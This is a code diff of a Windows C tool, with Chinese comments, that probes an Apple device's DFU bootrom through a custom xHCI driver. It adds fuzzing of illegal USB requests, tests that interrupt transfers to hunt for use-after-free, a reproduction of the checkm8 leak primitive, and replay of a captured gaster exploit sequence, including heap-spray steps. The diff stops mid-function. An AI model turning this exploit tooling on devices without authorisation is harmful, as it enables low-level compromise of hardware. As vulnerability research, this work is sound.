@@ -38,6 +38,8 @@ static void SpeakText(const wchar_t *text)
 #define IMAG_XHCI_CFGEP  CTL_CODE(FILE_DEVICE_UNKNOWN, 0x90B, METHOD_BUFFERED, FILE_ANY_ACCESS)
 #define IMAG_XHCI_EVALCTX CTL_CODE(FILE_DEVICE_UNKNOWN, 0x90C, METHOD_BUFFERED, FILE_ANY_ACCESS)
 #define IMAG_XHCI_SETBSR  CTL_CODE(FILE_DEVICE_UNKNOWN, 0x90D, METHOD_BUFFERED, FILE_ANY_ACCESS)
+#define IMAG_XHCI_SETFLAGS CTL_CODE(FILE_DEVICE_UNKNOWN, 0x918, METHOD_BUFFERED, FILE_ANY_ACCESS)
+#define IMAG_XHCI_STATS   CTL_CODE(FILE_DEVICE_UNKNOWN, 0x91B, METHOD_BUFFERED, FILE_ANY_ACCESS)
 #define IMAG_XHCI_REBUILD CTL_CODE(FILE_DEVICE_UNKNOWN, 0x917, METHOD_BUFFERED, FILE_ANY_ACCESS)
 #define IMAG_XHCI_PROBE   CTL_CODE(FILE_DEVICE_UNKNOWN, 0x90E, METHOD_BUFFERED, FILE_ANY_ACCESS)
 #define IMAG_XHCI_CAPS    CTL_CODE(FILE_DEVICE_UNKNOWN, 0x90F, METHOD_BUFFERED, FILE_ANY_ACCESS)
@@ -68,9 +70,65 @@ static HANDLE h;
 /* 通用控制传输：返回 NTSTATUS 结果码，*pcc 带回 xHCI 完成码，数据拷到 out */
 static unsigned short g_ctrl_to = 1500;   /* 控制传输超时 ms，可按抓包调整 */
 
+
+/* ================= 全量埋点（对比 macOS 抓包用）=================
+   每个控制传输记一行：阶段、请求、wLength/数据长度、完成码、耗时、包数。
+   包数 = ceil(数据长度 / 64)：这是我们能控制、又会直接影响设备侧分配的变量。 */
+static FILE *g_tlog = NULL;
+static LARGE_INTEGER g_freq, g_t0;
+static const char *g_phase = "init";
+static long long g_traceStart = 0;
+
+static long long now_us(void)
+{
+    LARGE_INTEGER c;
+    QueryPerformanceCounter(&c);
+    if (!g_freq.QuadPart) QueryPerformanceFrequency(&g_freq);
+    if (!g_t0.QuadPart) g_t0 = c;
+    return (long long)((c.QuadPart - g_t0.QuadPart) * 1000000LL / g_freq.QuadPart);
+}
+
+/* 忙等：checkm8 收尾的间隔是几百微秒，Sleep 的精度（15.6ms）差三个数量级 */
+static void busy_us(unsigned long us)
+{
+    long long t0 = now_us();
+    while (now_us() - t0 < (long long)us) { /* spin */ }
+}
+
+static void tlog_open(void)
+{
+    g_tlog = fopen("trace-win.csv", "w");
+    g_traceStart = now_us();
+    if (g_tlog) {
+        fprintf(g_tlog, "t_us,phase,dir,rt,req,val,idx,wlen,dlen,cc,pkts,dur_us\n");
+        fflush(g_tlog);
+    }
+}
+
+static void tlog_mark(const char *phase)
+{
+    g_phase = phase;
+    if (g_tlog) {
+        fprintf(g_tlog, "%lld,MARK,--,,,,,,,0,0,0\n", now_us() - g_traceStart);
+        fflush(g_tlog);
+    }
+}
+
+static void tlog_row(int rt, int req, int val, int idx, int wlen, int dlen,
+                     unsigned long cc, long long dur)
+{
+    int pk = (dlen > 0) ? ((dlen + 63) / 64) : 0;
+    if (!g_tlog) return;
+    fprintf(g_tlog, "%lld,%s,%s,0x%02X,0x%02X,0x%04X,0x%04X,%d,%d,%lu,%d,%lld\n",
+            now_us() - g_traceStart, g_phase, (rt & 0x80) ? "IN" : "OUT",
+            rt & 0xFF, req & 0xFF, val & 0xFFFF, idx & 0xFFFF, wlen, dlen, cc, pk, dur);
+    fflush(g_tlog);
+}
+
 static int do_ctrl(int rt, int req, int val, int idx, int len,
                    unsigned char *outbuf, unsigned long *pcc)
 {
+    long long _t0 = now_us();
     static unsigned char buf[8192];
     CTRL_REQ q;
     DWORD got = 0;
@@ -83,6 +141,7 @@ static int do_ctrl(int rt, int req, int val, int idx, int len,
     CTRL_REQ *rr = (CTRL_REQ *)buf;
     if (pcc) *pcc = rr->outcc;
     if (outbuf) memcpy(outbuf, buf + sizeof(CTRL_REQ), len > 0 && len < 4096 ? len : 0);
+    tlog_row(rt, req, val, idx, len, len, (pcc ? *pcc : 0), now_us() - _t0);
     return r;
 }
 
@@ -125,6 +184,7 @@ typedef struct {
     unsigned char  rt, req;
     unsigned short val, idx, len;
     unsigned short dataLen;      /* 0 = 与 len 相同；否则数据阶段单独长度 */
+    unsigned long  setupDelayUs; /* SETUP 与数据之间的间隙 */
     unsigned long  delayUs;
     unsigned long  outcc, outsent, outnt, outrestart;
     unsigned long  outdata[4];
@@ -142,28 +202,31 @@ static void udelay(unsigned long us)
 
 /* 提交后取消：返回 xHCI 完成码，*sent = 实际传输字节数 */
 static unsigned long g_lastRst = 0;
-static unsigned short g_asyncDataLen = 0;   /* 非 0 时覆盖 async 的数据阶段长度 */
+static unsigned short g_asyncDataLen = 0;
+static unsigned long  g_asyncSetupDelay = 0;   /* SETUP 与数据之间的间隙 */   /* 非 0 时覆盖 async 的数据阶段长度 */
 static unsigned long  g_a5DelayUs = 250;
 static unsigned long  g_a5LastData[4] = {0};  /* 最近一次 async 收到的前 16 字节 */     /* A5 每次传输后等多久再取消 */
 
 
 /* fire-and-forget: submit SETUP(+DATA) only, no wait, no cancel */
 static unsigned long submit_ctrl(int rt, int req, int val, int idx, int len,
-                                 const unsigned char *data)
+                                 const unsigned char *data, int dataLen)
 {
     static unsigned char inbuf[64 + 4096];
     ASYNC_REQ q;
+    int dlen = dataLen ? dataLen : len;
     ZeroMemory(&q, sizeof(q));
     q.rt = (unsigned char)rt; q.req = (unsigned char)req;
     q.val = (unsigned short)val; q.idx = (unsigned short)idx;
     q.len = (unsigned short)len;
+    q.dataLen = (unsigned short)dlen;
     q.delayUs = 0;
     memcpy(inbuf, &q, sizeof(q));
-    if (len && data) memcpy(inbuf + sizeof(q), data, len);
+    if (dlen && data) memcpy(inbuf + sizeof(q), data, dlen);
     {
         DWORD g = 0;
         unsigned long out = 0;
-        ioctl(IMAG_XHCI_SUBMIT, inbuf, sizeof(q) + (len ? len : 0), &out, sizeof(out), &g);
+        ioctl(IMAG_XHCI_SUBMIT, inbuf, sizeof(q) + (dlen ? dlen : 0), &out, sizeof(out), &g);
         return out;
     }
 }
@@ -172,6 +235,7 @@ static unsigned long async_ctrl(int rt, int req, int val, int idx, int len,
                                 const unsigned char *data, unsigned long delayUs,
                                 unsigned long *sent)
 {
+    long long _t0 = now_us();
     static unsigned char inbuf[64 + 4096];
     static unsigned char outbuf[64];
     ASYNC_REQ q;
@@ -180,6 +244,7 @@ static unsigned long async_ctrl(int rt, int req, int val, int idx, int len,
     q.val = (unsigned short)val; q.idx = (unsigned short)idx;
     q.len = (unsigned short)len;
     q.dataLen = g_asyncDataLen ? g_asyncDataLen : (unsigned short)len;
+    q.setupDelayUs = g_asyncSetupDelay;
     q.delayUs = delayUs;
     memcpy(inbuf, &q, sizeof(q));
     {
@@ -192,6 +257,7 @@ static unsigned long async_ctrl(int rt, int req, int val, int idx, int len,
     if (sent) *sent = rr->outsent;
     memcpy(g_a5LastData, rr->outdata, sizeof(g_a5LastData));
     g_lastRst = rr->outrestart;
+    tlog_row(rt, req, val, idx, len, (int)rr->outsent, rr->outcc, now_us() - _t0);
     return rr->outcc;
 }
 
@@ -302,8 +368,589 @@ static int a5_pid(void)
     return b[10] | (b[11] << 8);
 }
 
-/* 端口复位 = 总线复位（SE0），并打印驱动返回的四个诊断值：
-   stage 走到 3 才算完成复位+寻址；portsc 用来确认端口真的重新训练过。 */
+/* 验证「总线复位之后 offset 是否保留」：每次复位后发一个 256 字节 DNLOAD。
+   如果 offset 真的累计，若干轮后会撞上 capacity 检查（err=8）。 */
+static int cmd_dfutest2(unsigned long port)
+{
+    unsigned char buf[0x800];
+    unsigned char st[8];
+    unsigned long cc = 0, cc2 = 0;
+    int i;
+
+    int noreset = getenv("NO_RESET") != NULL;
+    int total = getenv("N") ? atoi(getenv("N")) : 12;
+    int chunk = getenv("BIG") ? 0x800 : 0x100;
+    a5_reset((int)port);
+
+    for (i = 0; i < total; i++) {
+        if (!noreset) a5_reset((int)port);
+        memset(buf, 0x55, sizeof(buf));
+        do_ctrl_out(0x21, 1, 0, 0, chunk, buf, &cc);
+        memset(st, 0, sizeof(st));
+        do_ctrl(0xA1, 3, 0, 0, 6, st, &cc2);
+        if (cc != 1 || st[0] != 0 || (i % 32) == 0)
+            printf("[%d] DNLOAD(%d) cc=%lu | status=%u state=%u  (已写 %d KB)\n",
+                   i, chunk, cc, st[0], st[4], (i + 1) * chunk / 1024);
+        if (cc != 1 || st[0] != 0) { printf(">>> 异常停止于第 %d 次\n", i); break; }
+    }
+    do_ctrl_out(0x21, 4, 0, 0, 0, NULL, &cc);
+    printf("CLRSTATUS cc=%lu\n", cc);
+
+    /* 关键：ERROR 之后清状态，再发一个小包，看 offset 是否被一起清零 */
+    memset(buf, 0x11, sizeof(buf));
+    do_ctrl_out(0x21, 1, 0, 0, 0x40, buf, &cc);
+    memset(st, 0, sizeof(st));
+    do_ctrl(0xA1, 3, 0, 0, 6, st, &cc2);
+    printf("CLRSTATUS 后 DNLOAD(64) cc=%lu status=%u state=%u\n", cc, st[0], st[4]);
+    return 0;
+}
+
+
+/* DFU 上传镜像（合法流程）：2048 字节一块、wValue=块号、末尾零长度块。
+   用于上传正版 iBSS —— 签名由 bootrom 离线校验，不需要 TSS。 */
+static int cmd_dfuimg(unsigned long port, const char *path)
+{
+    FILE *f = fopen(path, "rb");
+    unsigned char st[8];
+    unsigned char *img;
+    long n, off = 0;
+    int blk = 0, len;
+    unsigned long cc = 0, c2 = 0;
+
+    if (!f) { printf("打不开 %s\n", path); return 1; }
+    fseek(f, 0, SEEK_END); n = ftell(f); fseek(f, 0, SEEK_SET);
+    img = (unsigned char *)malloc(n);
+    if (!img) { fclose(f); return 1; }
+    if (fread(img, 1, n, f) != (size_t)n) { fclose(f); free(img); return 1; }
+    fclose(f);
+    printf("镜像 %s, %ld 字节\n", path, n);
+
+    a5_reset((int)port);
+    while (off < n) {
+        len = (n - off > 2048) ? 2048 : (int)(n - off);
+        do_ctrl_out(0x21, 1, blk, 0, len, img + off, &cc);
+        memset(st, 0, sizeof(st));
+        do_ctrl(0xA1, 3, 0, 0, 6, st, &c2);
+        if (cc != 1) {
+            printf("块 %d 失败 cc=%lu status=%u state=%u\n", blk, cc, st[0], st[4]);
+            free(img); return 1;
+        }
+        if ((blk % 16) == 0) printf("  块 %d  (%ld/%ld)\n", blk, off, n);
+        off += len; blk++;
+    }
+    do_ctrl_out(0x21, 1, blk, 0, 0, NULL, &cc);
+    printf("末尾零长度块 wValue=%d cc=%lu\n", blk, cc);
+    free(img);
+
+    printf("等待设备跳转到 iBSS…\n");
+    Sleep(3000);
+    memset(st, 0, sizeof(st));
+    do_ctrl(0x80, 6, 0x0100, 0, 18, st, &cc);
+    printf("重新枚举 cc=%lu idV=%02X%02X idP=%02X%02X\n", cc, st[9], st[8], st[11], st[10]);
+    return 0;
+}
+
+
+/* 一次性批量测试：把静态分析里所有"未覆盖但合法"的请求全打一遍。
+   每步之后用 GETSTATE 判断设备是否还活着，死了立刻停并报告停在哪一步。 */
+static int alive(unsigned long *ccout)
+{
+    unsigned char st[4] = {0};
+    unsigned long cc = 0;
+    do_ctrl(0xA1, 5, 0, 0, 1, st, &cc);
+    if (ccout) *ccout = cc;
+    return cc == 1;
+}
+
+static int cmd_dfubatch(unsigned long port)
+{
+    unsigned char buf[0x800];
+    unsigned char st[8];
+    unsigned long cc = 0;
+    int i, bad = 0;
+
+    {
+        unsigned long d6[2] = { 0, 0 };
+        int r = ioctl(IMAG_XHCI_REBUILD, NULL, 0, d6, sizeof(d6), NULL);
+        printf("rebuild rc=%d slot=%lu st=%lu\n", r, d6[0], d6[1]);
+    }
+    a5_reset((int)port);
+
+    /* A. UPLOAD（bRequest 2）——从未测过，若实现即内存读取通道 */
+    for (i = 0; i < 3; i++) {
+        static const int ln[3] = { 8, 64, 0x800 };
+        memset(buf, 0, sizeof(buf));
+        do_ctrl(0xA1, 2, 0, 0, ln[i], buf, &cc);
+        printf("A UPLOAD len=%4d cc=%lu\n", ln[i], cc);
+        if (cc == 1) {
+            printf("   ★ 返回数据: %02X %02X %02X %02X %02X %02X %02X %02X\n",
+                   buf[0], buf[1], buf[2], buf[3], buf[4], buf[5], buf[6], buf[7]);
+        }
+    }
+
+    /* B. DETACH（bRequest 0） */
+    do_ctrl_out(0x21, 0, 0, 0, 0, NULL, &cc);
+    printf("B DETACH cc=%lu\n", cc);
+
+    /* C/D/E. 端点收件人的 GET_STATUS / CLEAR_FEATURE / SET_FEATURE，wIndex 扫 0..7 */
+    for (i = 0; i < 8; i++) {
+        memset(st, 0, sizeof(st));
+        do_ctrl(0x82, 0, 0, i, 2, st, &cc);
+        printf("C GET_STATUS ep%d cc=%lu", i, cc);
+        do_ctrl_out(0x02, 1, 0, i, 0, NULL, &cc);
+        printf(" | CLEAR_FEATURE cc=%lu", cc);
+        do_ctrl_out(0x02, 3, 0, i, 0, NULL, &cc);
+        printf(" | SET_FEATURE cc=%lu\n", cc);
+    }
+
+    /* F. SET_FEATURE device（含 test mode 分支） */
+    for (i = 0; i < 4; i++) {
+        do_ctrl_out(0x00, 3, i, 0, 0, NULL, &cc);
+        printf("F SET_FEATURE dev val=%d cc=%lu\n", i, cc);
+    }
+
+    /* G. SET_CONFIGURATION 0/1/2 */
+    for (i = 0; i < 3; i++) {
+        do_ctrl_out(0x00, 9, i, 0, 0, NULL, &cc);
+        printf("G SET_CONFIG %d cc=%lu\n", i, cc);
+    }
+
+    /* H. GET/SET_INTERFACE */
+    for (i = 0; i < 4; i++) {
+        memset(st, 0, sizeof(st));
+        do_ctrl(0x81, 10, 0, i, 1, st, &cc);
+        printf("H GET_INTERFACE %d cc=%lu", i, cc);
+        do_ctrl_out(0x01, 11, 0, i, 0, NULL, &cc);
+        printf(" | SET_INTERFACE cc=%lu\n", cc);
+    }
+
+    if (!alive(&cc)) { printf(">>> 设备在标准请求阶段失去响应\n"); return 0; }
+
+    /* I. manifest 状态机：DNLOAD(0x800) → DNLOAD(0) → GETSTATUS ×4 */
+    memset(buf, 0x5A, sizeof(buf));
+    do_ctrl_out(0x21, 1, 0, 0, 0x800, buf, &cc);
+    printf("I DNLOAD(2048) cc=%lu\n", cc);
+    do_ctrl_out(0x21, 1, 0, 0, 0, NULL, &cc);
+    printf("I DNLOAD(0)    cc=%lu\n", cc);
+    for (i = 0; i < 4; i++) {
+        memset(st, 0, sizeof(st));
+        do_ctrl(0xA1, 3, 0, 0, 6, st, &cc);
+        printf("I GETSTATUS[%d] cc=%lu bytes=%02X %02X %02X %02X %02X %02X state=%u\n",
+               i, cc, st[0], st[1], st[2], st[3], st[4], st[5], st[4]);
+        if (cc != 1) { bad++; break; }
+    }
+
+    /* J. 配置切换 × 传输：如果 SET_CONFIGURATION 会释放/重建缓冲，
+         而 DFU 仍持有旧指针，这里会暴露（UAF 候选，全部合法包） */
+    memset(buf, 0x33, sizeof(buf));
+    do_ctrl_out(0x21, 1, 0, 0, 0x800, buf, &cc);
+    printf("J DNLOAD(2048) cc=%lu\n", cc);
+    for (i = 0; i < 3; i++) {
+        do_ctrl_out(0x00, 9, 0, 0, 0, NULL, &cc);
+        printf("J SET_CONFIG(0) cc=%lu", cc);
+        do_ctrl_out(0x00, 9, 1, 0, 0, NULL, &cc);
+        printf(" | SET_CONFIG(1) cc=%lu", cc);
+        memset(buf, 0x44, sizeof(buf));
+        do_ctrl_out(0x21, 1, 0, 0, 0x800, buf, &cc);
+        printf(" | DNLOAD cc=%lu\n", cc);
+        if (!alive(&cc)) { printf(">>> 配置切换后设备失去响应（第 %d 轮）\n", i); return 1; }
+    }
+
+    /* K. 用「总线复位」打断未完成的数据阶段——xHCI 能做的唯一一种打断。
+       设备侧若在复位时释放缓冲却留下描述符，后续传输就会踩到已释放内存。 */
+    for (i = 0; i < 3 && !getenv("SKIP_K"); i++) {
+        /* 异步提交 0x800 的 DNLOAD，但只发 64 字节；200µs 后 Stop EP，
+           再立刻端口复位——设备侧此时正处在"数据没传完"的中间态 */
+        memset(buf, 0x66, sizeof(buf));
+        g_asyncDataLen = 0x40;
+        async_ctrl(0x21, 1, 0, 0, 0x800, buf, 200, &cc);
+        g_asyncDataLen = 0;
+        printf("K[%d] 半截传输后立刻总线复位\n", i);
+        a5_reset((int)port);
+        if (!alive(&cc)) { printf(">>> 复位打断后设备失去响应（第 %d 轮）\n", i); goto K_done; }
+        memset(buf, 0x77, sizeof(buf));
+        do_ctrl_out(0x21, 1, 0, 0, 0x800, buf, &cc);
+        printf("K[%d] 复位后 DNLOAD cc=%lu\n", i, cc);
+        if (!alive(&cc)) { printf(">>> 复位后 DNLOAD 导致设备失去响应\n"); goto K_done; }
+    }
+
+    K_done: ;
+
+    /* L. 非法配置号：ROM 的 case 9 没有任何范围检查，
+       看看把配置设成 0xFF/0x100/0xFFFF 之后，接口回调会做什么 */
+    for (i = 0; i < 4; i++) {
+        unsigned short v = (unsigned short)(i == 0 ? 0xFF : (i == 1 ? 0x100 : (i == 2 ? 0xFFFF : 0x7F)));
+        do_ctrl_out(0x00, 9, v, 0, 0, NULL, &cc);
+        printf("L[%d] SET_CONFIG(0x%04X) cc=%lu ", i, v, cc);
+        memset(st, 0, sizeof(st));
+        do_ctrl(0xA1, 3, 0, 0, 6, st, &cc);
+        printf("| GETSTATUS cc=%lu state=%u ", cc, st[4]);
+        memset(buf, 0x99, sizeof(buf));
+        do_ctrl_out(0x21, 1, 0, 0, 0x800, buf, &cc);
+        printf("| DNLOAD cc=%lu\n", cc);
+        if (!alive(&cc)) { printf(">>> 非法配置号导致设备失去响应（0x%04X）\n", v); return 1; }
+    }
+
+    if (!alive(&cc)) printf(">>> manifest 之后设备失去响应\n");
+    else printf("批量测试结束，设备仍存活\n");
+    return bad;
+}
+
+
+/* TEST_MODE 深挖：SET_FEATURE(wValue=2) 的高字节是 test selector。
+   ROM 里只做了 &0xf，没有校验 <=5 —— 试 0..15，看有没有越界/异常。 */
+static int cmd_dfutm(unsigned long port)
+{
+    unsigned long cc = 0;
+    int sel;
+
+    int sel0 = getenv("SEL") ? atoi(getenv("SEL")) : 0;
+    int sel1 = getenv("SEL") ? sel0 + 1 : 16;
+
+    a5_reset((int)port);
+    for (sel = sel0; sel < sel1; sel++) {
+        do_ctrl_out(0x00, 3, 2, (sel << 8), 0, NULL, &cc);
+        printf("sel=%2d SET_FEATURE(TEST_MODE) cc=%lu", sel, cc);
+        if (!alive(&cc)) {
+            int stg = a5_reset((int)port);
+            printf("  → 设备无响应，复位 stage=%d", stg);
+            if (!alive(&cc)) { printf("（复位也无法恢复）\n>>> 卡在 sel=%d\n", sel); return 1; }
+            printf("（复位后恢复）\n");
+        } else {
+            printf("  仍存活\n");
+        }
+    }
+    return 0;
+}
+
+
+
+/* checkm8 的 leak 原语：GET_DESCRIPTOR(string 4) 长度 0xC0，
+   用极短超时中止 IN 传输，再重新请求看是否读到残留内存。 */
+static int cmd_dfuleak(unsigned long port)
+{
+    static const unsigned long delays[6] = { 5, 20, 60, 150, 400, 1000 };
+    unsigned char buf[0x120];
+    unsigned long cc = 0, sent = 0;
+    int i, k;
+
+    a5_reset((int)port);
+    for (i = 0; i < 6; i++) {
+        unsigned long d6[2] = { 0, 0 };
+        memset(buf, 0, sizeof(buf));
+        async_ctrl(0x80, 6, 0x0304, 0x040A, 0xC0, NULL, delays[i], &sent);
+        /* 中止会在 EP0 环里留下未完成的 TD，必须重建槽位才能继续发请求
+           （libusb 下这是 HCD 自动做的，我们没有那层，得手动来） */
+        ioctl(IMAG_XHCI_REBUILD, NULL, 0, d6, sizeof(d6), NULL);
+        memset(buf, 0, sizeof(buf));
+        do_ctrl(0x80, 6, 0x0304, 0x040A, 0xC0, buf, &cc);
+        printf("delay=%4luus sent=%3lu cc=%lu | desc_len=%u tail[0xA6..0xC0]: ",
+               delays[i], sent, cc, buf[0]);
+        for (k = 0xA6; k < 0xC0; k++) printf("%02X", buf[k]);
+        printf("\n");
+        if (!alive(&cc)) { printf(">>> 设备失联\n"); return 1; }
+    }
+    return 0;
+}
+
+
+static void a7_beep(int times);
+
+/* 100% 回放抓包：按 a7replay.bin 的顺序重放请求。
+   kind=1：设备自己复位，静默等它回来；
+   kind=2：gaster 提示"拔插"的位置，蜂鸣提醒用户操作。 */
+static int cmd_replay(unsigned long port, const char *path)
+{
+    FILE *f = fopen(path, "rb");
+    unsigned char *buf;
+    long sz;
+    int n = 0;
+    unsigned long cc = 0;
+
+    if (!f) { printf("打不开 %s\n", path); return 1; }
+    fseek(f, 0, SEEK_END); sz = ftell(f); fseek(f, 0, SEEK_SET);
+    buf = (unsigned char *)malloc(sz);
+    if (!buf || fread(buf, 1, sz, f) != (size_t)sz) { printf("读失败\n"); return 1; }
+    fclose(f);
+    if (memcmp(buf, "A7RP", 4) != 0) { printf("不是回放表\n"); return 1; }
+    n = *(int *)(buf + 4);
+    printf("回放 %d 条\n", n);
+
+    a5_reset((int)port);
+    g_ctrl_to = 80;           /* 回放：IN 只等 80ms，OUT 走异步 */
+    {
+        unsigned char *p = buf + 8;
+        unsigned char *end = buf + sz;
+        int idx = 0;
+        while (p + 4 <= end && idx < n) {
+            unsigned kind = *(unsigned *)p; p += 4;
+            if (kind == 1 || kind == 2) {
+                p += 4;   /* 记录里还有一个保留字段 */
+                int k, wait = 60;
+                char ser[256];
+                if (kind == 2) {
+                    int gone = 0, t;
+                    a7_beep(2);
+                    printf("\n>>> 请拔插设备（断开听两声，插回听一声）\n");
+                    /* 先等设备断开，再等它回来 —— 不会因为错过 7 秒而失败 */
+                    for (t = 0; t < 60; t++) {
+                        unsigned long die[2] = { 1, 0x103 };
+                        ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+                        Sleep(200);
+                        ZeroMemory(ser, sizeof(ser));
+                        read_serial(ser, sizeof(ser));
+                        if (!strstr(ser, "CPID:")) { gone = 1; break; }
+                        if ((t % 5) == 4) a7_beep(1);
+                    }
+                    printf(gone ? "  已断开，等待插回...\n" : "  没等到断开，继续等插回\n");
+                    wait = 60;
+                } else {
+                    printf("  [自动等待设备复位] ");
+                    Sleep(600);
+                }
+                ZeroMemory(ser, sizeof(ser));
+                for (k = 0; k < wait; k++) {
+                    unsigned long die[2] = { 1, 0x103 };
+                    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+                    Sleep(300);
+                    ZeroMemory(ser, sizeof(ser));
+                    read_serial(ser, sizeof(ser));
+                    if (strstr(ser, "CPID:")) break;
+                }
+                if (kind == 2) a7_beep(1);
+                if (!strstr(ser, "CPID:")) {
+                    printf("等不到设备，停在第 %d 条\n", idx);
+                    free(buf);
+                    return 2;
+                }
+                printf("设备: %s\n", ser);
+                idx++;
+                continue;
+            }
+            {
+                unsigned delay = *(unsigned *)p; p += 4;
+                unsigned char dirn = *p++, rt = *p++, req = *p++;
+                unsigned short val = *(unsigned short *)p; p += 2;
+                unsigned short widx = *(unsigned short *)p; p += 2;
+                unsigned short wlen = *(unsigned short *)p; p += 2;
+                unsigned dlen = *(unsigned *)p; p += 4;
+                unsigned char *data = p; p += dlen;
+
+                if (delay > 2000) delay = 2000;
+                if (delay >= 1000) Sleep(delay / 1000);
+                else udelay(delay);
+
+                if (dirn) {
+                    static unsigned char ib[0x1000];
+                    memset(ib, 0, sizeof(ib));
+                    if (wlen == 64 && val == 0x0304) {
+                        /* spray 阶段的 leak 探测：发了就中止，不等结果 */
+                        unsigned long s2 = 0;
+                        async_ctrl(rt, req, val, widx, wlen, NULL, 40, &s2);
+                        cc = 1;
+                    } else {
+                        do_ctrl(rt, req, val, widx, wlen, ib, &cc);
+                    }
+                } else {
+                    /* gaster 对 OUT 是"发了不等"，这里也异步：60µs 后 Stop EP */
+                    unsigned long s2 = 0;
+                    g_asyncDataLen = dlen;
+                    async_ctrl(rt, req, val, widx, wlen, dlen ? data : NULL, 60, &s2);
+                    g_asyncDataLen = 0;
+                    cc = 1;
+                }
+                idx++;
+                if ((idx % 100) == 0) printf("  [%d/%d]\n", idx, n);
+            }
+        }
+    }
+    printf("回放结束\n");
+    free(buf);
+    return 0;
+}
+
+/* 读 DFU 字符串描述符，确认机型/产品名 */
+static int cmd_dfuserial(unsigned long port)
+{
+    unsigned char buf[0x120];
+    unsigned long cc = 0;
+    int i, n = 0;
+
+    a5_reset((int)port);
+    for (n = 0; n <= 8; n++) {
+        memset(buf, 0, sizeof(buf));
+        do_ctrl(0x80, 6, 0x0300 | n, 0x0409, 0x100, buf, &cc);
+        printf("idx=%d cc=%lu len=%u : ", n, cc, buf[0]);
+        for (i = 2; i < buf[0] && i < 0xF0; i += 2) if (buf[i]) putchar(buf[i]);
+        printf("\n");
+    }
+    return 0;
+}
+
+
+/* 与 dfutest5 同样的思路，但用 CLRSTATUS 代替 ABORT：
+   CLRSTATUS 不会 halt EP0，这样后续 DNLOAD 的失败才能归因到 b54 残留。 */
+static int cmd_dfutest6(unsigned long port)
+{
+    unsigned char buf[0x800];
+    unsigned char st[8];
+    unsigned long cc = 0, cc2 = 0, sent = 0;
+    int i;
+
+    a5_reset((int)port);
+    for (i = 0; i < 3; i++) {
+        int cut = (i == 0) ? 64 : ((i == 1) ? 0x200 : 0x7C0);
+        memset(buf, 0x77, sizeof(buf));
+        g_asyncDataLen = (unsigned short)cut;
+        cc = async_ctrl(0x21, 1, 0, 0, 0x800, buf, 5000, &sent);
+        g_asyncDataLen = 0;
+        printf("[%d] 截断 cut=%d sent=%lu cc=%lu | ", i, cut, sent, cc);
+
+        do_ctrl_out(0x21, 4, 0, 0, 0, NULL, &cc2);   /* CLRSTATUS */
+        memset(st, 0, sizeof(st));
+        do_ctrl(0xA1, 5, 0, 0, 1, st, &cc2);
+        printf("CLRSTATUS cc=%lu GETSTATE=%lu state=%u | ", cc2, cc2, st[0]);
+
+        memset(buf, 0x88, sizeof(buf));
+        do_ctrl_out(0x21, 1, 0, 0, 0x800, buf, &cc2);
+        memset(st, 0, sizeof(st));
+        do_ctrl(0xA1, 3, 0, 0, 6, st, &cc2);
+        printf("再 DNLOAD(0x800) cc=%lu status=%u state=%u\n", cc2, st[0], st[4]);
+
+        a5_reset((int)port);
+    }
+    return 0;
+}
+
+
+/* 验证「传输被打断后 b54 偏移是否残留」：
+   DNLOAD(0x800) 只发一部分 → 立刻 ABORT 顶掉 → 再发完整 DNLOAD(0x800)。
+   若 b54 残留，第二次会在最后一包 stall；若被正确清零，第二次应完整成功。 */
+static int cmd_dfutest5(unsigned long port)
+{
+    static const int cuts[3] = { 64, 0x200, 0x7C0 };
+    unsigned char buf[0x800];
+    unsigned char st[8];
+    unsigned long cc = 0, cc2 = 0, sent = 0;
+    int i;
+
+    a5_reset((int)port);
+    for (i = 0; i < 3; i++) {
+        int cut = cuts[i];
+        memset(buf, 0x77, sizeof(buf));
+        g_asyncDataLen = (unsigned short)cut;      /* wLength 仍是 0x800，只发 cut 字节 */
+        cc = async_ctrl(0x21, 1, 0, 0, 0x800, buf, 5000, &sent);
+        g_asyncDataLen = 0;
+        printf("[%d] 部分传输 cut=%d 实际发出=%lu cc=%lu\n", i, cut, sent, cc);
+
+        do_ctrl_out(0x21, 6, 0, 0, 0, NULL, &cc2);  /* ABORT 顶掉 */
+        printf("     ABORT cc=%lu\n", cc2);
+
+        memset(buf, 0x88, sizeof(buf));
+        do_ctrl_out(0x21, 1, 0, 0, 0x800, buf, &cc2);
+        memset(st, 0, sizeof(st));
+        do_ctrl(0xA1, 3, 0, 0, 6, st, &cc2);
+        printf("     再次 DNLOAD(0x800) cc=%lu status=%u state=%u\n", cc2, st[0], st[4]);
+
+        a5_reset((int)port);                        /* 每轮复位重来 */
+    }
+    return 0;
+}
+
+
+/* 描述符组合探测：GET_DESCRIPTOR(type, index, wLength) 的边界组合。
+   判据：如果某组合之后设备连 GETSTATE 都不回，说明踩到了未处理路径。 */
+static int cmd_dfutest4(unsigned long port)
+{
+    static const unsigned short lens[5] = { 0, 1, 0x12, 0x100, 0xFFFF };
+    unsigned char buf[0x200];
+    unsigned char st[8];
+    unsigned long cc = 0, cc2 = 0;
+    int typ, idx, k, bad = 0;
+
+    a5_reset((int)port);
+    for (typ = 1; typ <= 7; typ++) {
+        for (idx = 0; idx < 12; idx++) {
+            for (k = 0; k < 5; k++) {
+                memset(buf, 0, sizeof(buf));
+                do_ctrl(0x80, 6, (typ << 8) | idx, 0, lens[k], buf, &cc);
+                memset(st, 0, sizeof(st));
+                do_ctrl(0xA1, 5, 0, 0, 1, st, &cc2);
+                if (cc != 1 || cc2 != 1) {
+                    printf("type=%d idx=%d len=%u -> cc=%lu alive=%lu state=%u\n",
+                           typ, idx, lens[k], cc, cc2, st[0]);
+                    bad++;
+                }
+                if (cc2 != 1) { printf(">>> 设备失去响应，停止\n"); return 0; }
+            }
+        }
+    }
+    printf("探测完成，异常组合 %d 个\n", bad);
+    return 0;
+}
+
+
+/* DFU 状态机验证：全部使用合法控制传输，不发任何越界数据。
+   目的：验证 ROM 里三个猜想
+     ① ABORT 只清 pending、不复位 offset
+     ② 零长度 DNLOAD 与正常 DNLOAD 的语义差异
+     ③ wLength 恰好 0x800 时缓冲无余量
+   最坏结果只是设备进 dfuERROR，CLRSTATUS 可回 idle，不会变砖。 */
+static int cmd_dfutest(unsigned long port)
+{
+    unsigned char buf[0x800];
+    unsigned long cc = 0;
+    int i, st;
+
+    st = a5_reset((int)port);
+    if (st < 3) { printf("端口复位/寻址未完成 stage=%d\n", st); return 1; }
+
+    memset(buf, 0, sizeof(buf));
+    do_ctrl(0xA1, 5, 0, 0, 1, buf, &cc);
